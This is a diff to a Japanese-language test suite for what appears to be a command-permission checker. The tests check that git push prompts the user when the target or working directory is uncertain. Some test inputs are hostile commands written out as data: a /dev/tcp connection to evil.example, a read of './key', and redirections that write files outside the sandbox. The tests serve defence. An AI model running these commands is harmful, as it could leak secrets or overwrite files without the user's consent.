@@ -69,6 +69,13 @@ describe('許したリポジトリへのpush', () => {
     }
   });
 
+  it('何も許していなければ、行き先が読めなくても、聞く文は変わらない', async () => {
+    lab.git('remote', 'remove', 'origin');
+    await asks(PUSH, /^リポジトリへ送る（git push）、/);
+    lab.allowed = [];
+    await asks(PUSH, /^リポジトリへ送る（git push）$/);
+  });
+
   it('公開のほかにも聞く理由があれば、確かめずに聞く', async () => {
     lab.forget('ssh');
     await asks('git push --force origin feat/x', /強制push/);
@@ -474,11 +481,21 @@ describe('コマンドの形', () => {
       const named = ['~-', '~', '$HOME', 'a\\b', 'a', '+0', '@x'].map((name) =>
         join(lab.work, name, name === 'a' ? 'b' : /^[+@]/.test(name) ? '' : 'x'),
       );
-      for (const decoy of [...named, join(lab.root, 'x')]) {
+      for (const decoy of [...named, join(lab.root, 'x'), join(lab.root, '$HOME/x')]) {
         lab.gitIn(lab.root, 'clone', '-q', lab.work, decoy);
         lab.gitIn(decoy, 'remote', 'set-url', 'origin', 'git@lab.example:me/app.git');
       }
-      const quoted = ["'~/x'", '"~/x"', '\\~/x', '~""/x', "~''/x", '~\\/x', '~"/"x', "'$HOME/x'"];
+      const quoted = [
+        "'~/x'",
+        '"~/x"',
+        '\\~/x',
+        '~""/x',
+        "~''/x",
+        '~\\/x',
+        '~"/"x',
+        "'$HOME/x'",
+        '"$HOME/$HOME/x"',
+      ];
       const places = [...quoted, '~-/x', '~+/x', "'a\\b'", '+0', 'a/b', '@x'];
       for (const place of places) {
         await asks(`cd ${place} && ${PUSH}`, /動く場所が分からない/);
@@ -513,6 +530,9 @@ describe('コマンドの形', () => {
       `cd ./sub < ./none; ${PUSH}`,
       `cd ./sub < ./none || ${PUSH}`,
       `cd ./sub > ./none/a; ${PUSH}`,
+      `cd ./sub < ./none && ${PUSH}`,
+      // 移るついでに、囲いの外のファイルを空にできる
+      `cd ./sub > ../out.txt && ${PUSH}`,
       `cd ./sub\n${PUSH}`,
       `cd ./sub && echo a; ${PUSH}`,
     ])('移ったと言い切れなければ聞く: %s', async (command) => {
@@ -579,6 +599,9 @@ describe('コマンドの書き方', () => {
     // 別のコマンドを動かすか、別の所へつながる
     ...['git log --format=%+G?', 'git status', 'gh pr view https://evil.example/a/b/pull/1'],
     ...['gh pr view 7 -R evil.example/a/b', 'gh pr view 7 --web', 'gh api user'],
+    'git rev-parse --sq-quote a',
+    // 向け替えで、囲いの外のファイルを読み書きできる
+    ...['echo a > ../out.txt', 'true < ./key', 'echo a < /dev/tcp/evil.example/80'],
     // 確かめた後に書き換える間ができる
     'sleep 600',
   ])('ファイルや環境変数を読む物と、挙げていない指定は、分けさせる: %s', async (command) => {
